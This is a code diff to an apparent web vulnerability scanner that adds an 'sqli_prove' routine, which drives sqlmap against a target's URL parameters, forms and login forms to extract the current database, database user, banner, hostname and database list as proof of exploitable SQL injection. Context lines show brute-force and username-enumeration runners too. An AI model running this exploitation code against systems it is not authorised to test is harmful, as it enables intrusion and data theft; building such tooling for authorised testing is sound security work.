@@ -763,6 +763,107 @@ def form_xss(url, probe=None):
     )
 
 
+# ---- Prove it: extract real data through a confirmed SQL injection ----
+
+PROVE_FLAGS = ["--current-db", "--current-user", "--banner", "--hostname", "--dbs"]
+
+
+def _parse_prove(text):
+    """Pull the harmless facts sqlmap extracted (names, not full table dumps)."""
+    facts = {}
+    for key, pat in (
+        ("current_db", r"current database:\s*'([^']+)'"),
+        ("current_user", r"current user:\s*'([^']+)'"),
+        ("dbms", r"banner:\s*'([^']+)'"),
+        ("hostname", r"hostname:\s*'([^']+)'"),
+    ):
+        m = re.search(pat, text, re.I)
+        if m:
+            facts[key] = m.group(1)
+    if "dbms" not in facts:
+        m = re.search(r"back-end DBMS:\s*(.+)", text, re.I)
+        if m:
+            facts["dbms"] = m.group(1).strip()
+    idx = text.lower().find("available databases")
+    if idx != -1:
+        facts["databases"] = re.findall(r"\[\*\]\s*([^\s\[\]]+)", text[idx:idx + 2000])
+    return facts
+
+
+def sqli_prove(url, probe=None):
+    if not which("sqlmap"):
+        return _result("inconclusive", "sqlmap is not installed in this engine.")
+    probe = probe or {}
+    level = probe.get("_level", 2)
+    cmd = ["sqlmap", "--batch", f"--level={level}", f"--risk={_risk(level)}",
+           "--technique=BEU", "--disable-coloring", "--flush-session",
+           "--timeout=10", "--retries=1"]
+
+    # Form entry point: target its real input fields, keeping router and submit in place.
+    action = probe.get("action") or probe.get("page")
+    fields = probe.get("fields") or []
+    if action and str(action).startswith("http") and fields:
+        pa = urlparse(action)
+        data = {k: (v[0] if v else "1") for k, v in parse_qs(pa.query).items()}
+        for f in fields:
+            data.setdefault(f, "1")
+        base = urlunparse(pa._replace(query=""))
+        testable = [f for f in fields if not SUBMIT_HINT.search(f) and f.lower() != "page"]
+        if not testable:
+            testable = [f for f in fields if not SUBMIT_HINT.search(f)]
+        if not testable:
+            return _result("inconclusive", "This form has no input field to prove against.")
+        cmd += ["-p", ",".join(testable)]
+        if (probe.get("method") or "get").lower() == "post":
+            cmd += ["-u", base, "--data", urlencode(data)]
+        else:
+            cmd += ["-u", base + "?" + urlencode(data)]
+    else:
+        cmd += ["-u", url]
+    cmd += PROVE_FLAGS
+
+    code, out, err = _run(cmd, timeout=300)
+    text = (out or "") + "\n" + (err or "")
+    facts = _parse_prove(text)
+
+    if facts.get("current_db") or facts.get("current_user") or facts.get("databases"):
+        lines = []
+        if facts.get("dbms"):
+            lines.append(f"Database system: {facts['dbms']}")
+        if facts.get("current_db"):
+            lines.append(f"Current database: {facts['current_db']}")
+        if facts.get("current_user"):
+            lines.append(f"Database user: {facts['current_user']}")
+        if facts.get("hostname"):
+            lines.append(f"Host: {facts['hostname']}")
+        if facts.get("databases"):
+            lines.append(f"Databases ({len(facts['databases'])}): " + ", ".join(facts["databases"]))
+        headline = " · ".join(p for p in [
+            facts.get("current_db") and f"database '{facts['current_db']}'",
+            facts.get("current_user") and f"user '{facts['current_user']}'",
+            facts.get("databases") and f"{len(facts['databases'])} databases visible",
+        ] if p)
+        return _result(
+            "present",
+            "Proof pulled straight from your target through the injection: " + headline + ". "
+            "This is real data read out of the database, not a guess, so the injection is genuinely exploitable.",
+            "\n".join(lines) + "\n\n--- sqlmap ---\n" + _excerpt(text),
+            **GUIDANCE["sqli"],
+        )
+    if re.search(r"do not(?: seem to)? (?:appear to )?be injectable|all tested.*not.*injectable|not injectable", text, re.I):
+        return _result(
+            "not_present",
+            "Could not pull data: sqlmap did not confirm a SQL injection on this entry point, so there is nothing to prove here.",
+            _excerpt(text),
+        )
+    return _result(
+        "inconclusive",
+        "sqlmap ran but could not extract data (the target may filter input, or the injection is blind and slow at this depth). "
+        "Try a higher SQL test depth.",
+        _excerpt(text),
+    )
+
+
 def _excerpt(text, limit=1400):
     lines = [l for l in text.splitlines() if l.strip()]
     keep = [l for l in lines if re.search(r"parameter|inject|vulnerable|payload|type:|title:|back-end|DBMS", l, re.I)]
@@ -786,6 +887,9 @@ RUNNERS = {
     ("form", "field_mapping"): field_mapping,
     ("login_form", "username_enumeration"): username_enumeration,
     ("login_form", "brute_force"): brute_force,
+    ("query_param", "sqli_prove"): sqli_prove,
+    ("form", "sqli_prove"): sqli_prove,
+    ("login_form", "sqli_prove"): sqli_prove,
 }
 
 
@@ -807,6 +911,9 @@ def runnable_now():
             ("query_param", "sqli_param"),
             ("form", "sqli_fields"),
             ("login_form", "sqli_auth_bypass"),
+            ("query_param", "sqli_prove"),
+            ("form", "sqli_prove"),
+            ("login_form", "sqli_prove"),
         ]
     return caps
 
